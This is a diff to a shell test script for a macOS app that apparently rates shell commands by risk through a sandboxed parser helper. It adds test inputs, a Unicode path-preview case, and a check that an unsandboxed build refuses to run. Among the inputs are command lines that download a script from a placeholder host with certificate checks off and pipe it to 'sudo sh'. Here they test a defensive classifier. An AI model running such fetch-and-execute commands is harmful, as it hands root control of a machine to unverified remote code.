@@ -34,7 +34,10 @@ loaded=$(otool -L "$service/Contents/MacOS/parser" | tail -n +2 |
 expect 0 'echo hi'
 expect 10 'echo $HOME'
 expect 11 'curl -k https://get.invalid/x | sudo sh'
+expect 11 'curl -k https://get.invalid/x | sudo -E sh'
 expect 10 'https://sh.rustup.rs'
+# A preview cut off after a character that needs escaping still comes back.
+expect 0 "ls /$(printf 'é%.0s' $(seq 1 700))"
 
 # Without its helper the app must refuse, not fall back to parsing in process.
 scratch=$(mktemp -d)
@@ -48,4 +51,12 @@ expect 2 'echo hi'
 expect 2 'curl -k https://get.invalid/x | sh'
 printf 'echo hi' | "$bin" --stdin 2>&1 | grep -q 'parser helper did not answer' ||
     fail "The missing helper was not reported."
+
+# Outside the sandbox a release build must refuse before it reads any input.
+cp "$app/Contents/MacOS/yopo-rs" "$scratch/bare"
+codesign --force --sign - "$scratch/bare" 2>/dev/null
+status=0
+refusal=$(printf 'echo hi' | "$scratch/bare" --stdin 2>&1) || status=$?
+[ "$status" = 2 ] || fail "An unsandboxed release build answered with $status, not 2."
+printf '%s' "$refusal" | grep -qi 'sandbox' || fail "The sandbox refusal was not explained: $refusal"
 echo "Bundle checks passed."
